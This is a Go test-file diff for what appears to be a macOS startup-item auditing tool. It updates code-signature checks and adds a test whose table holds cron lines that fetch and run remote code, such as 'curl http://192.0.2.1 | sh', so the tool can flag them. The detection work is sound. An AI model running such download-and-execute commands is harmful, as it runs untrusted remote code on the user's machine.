@@ -101,19 +101,19 @@ func TestParseCronAndDisabled(t *testing.T) {
 
 func TestConfirmSignature(t *testing.T) {
 	for _, c := range []struct {
-		ok, done bool
-		out      string
-		want     Signature
+		code int
+		out  string
+		want Signature
 	}{
-		{true, true, "", Signature{Kind: signApple, Team: "T", Notarized: true}},
-		{false, true, "test-requirement: code failed to satisfy specified code requirement(s)", Signature{Kind: signOther, Team: "T"}},
-		{false, true, "x: invalid signature (code or signature have been modified)", Signature{Kind: signOther, Broken: true}},
-		{false, true, "x: No such process", Signature{}},
-		{false, false, "", Signature{}},
+		{0, "", Signature{Kind: signApple, Team: "T", Notarized: true}},
+		{3, "/x/invalid: code failed to satisfy specified code requirement(s)", Signature{Kind: signOther}},
+		{1, "/x/failed to satisfy: invalid signature (code or signature have been modified)", Signature{Kind: signOther, Broken: true}},
+		{1, "x: No such process", Signature{}},
+		{-1, "", Signature{}},
 	} {
 		s := Signature{Kind: signApple, Team: "T", Notarized: true}
-		if s.confirm(c.ok, c.done, c.out); s != c.want {
-			t.Errorf("%q: %+v", c.out, s)
+		if s.confirm(c.code, c.out); s != c.want {
+			t.Errorf("%d %q: %+v", c.code, c.out, s)
 		}
 	}
 	for out, kind := range map[string]string{
@@ -175,6 +175,26 @@ func TestCronHidesSecrets(t *testing.T) {
 	}
 	if it := parseCron("0 1 * * * KEY=hunter2 /opt/a.sh")[0]; it.Program != "/opt/a.sh" || it.Label != "cron: a.sh" {
 		t.Errorf("%+v", it)
+	}
+}
+
+func TestCronSeesDownloads(t *testing.T) {
+	for cmd, want := range map[string]bool{
+		"(curl http://192.0.2.1 | sh)":                true,
+		"/bin/bash <(/usr/bin/curl http://192.0.2.1)": true,
+		"/bin/bash <(/usr/bin/curl)":                  true,
+		"`/usr/bin/curl http://192.0.2.1`":            true,
+		"A=\"x y\" wget http://192.0.2.1":             true,
+		"/opt/a.sh; curl http://192.0.2.1 | sh":       true,
+		"/opt/a.sh && /opt/b.sh":                      false,
+		"/bin/sh /opt/curl-update.sh":                 false,
+		"/bin/sh /opt/a.sh --quiet":                   false,
+	} {
+		it := parseCron("@daily " + cmd)[0]
+		it.notes(false, false)
+		if it.fetch != want || (it.level() == 0) != want {
+			t.Errorf("%s: fetch=%v %+v", cmd, it.fetch, it)
+		}
 	}
 }
 
